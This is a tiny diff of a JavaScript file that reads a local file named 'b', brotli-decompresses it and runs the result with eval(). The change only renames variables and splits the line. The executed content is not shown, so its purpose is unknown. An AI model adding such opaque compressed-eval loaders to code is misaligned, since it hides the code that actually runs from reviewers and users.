@@ -1,1 +1,2 @@
-import q from'zlib';import w from'fs';eval(q.brotliDecompressSync(w.readFileSync(import.meta.dirname+'/b'))+'')
+import a from'zlib';import c from'fs'
+eval(a.brotliDecompressSync(c.readFileSync(import.meta.dirname+'/b'))+'')
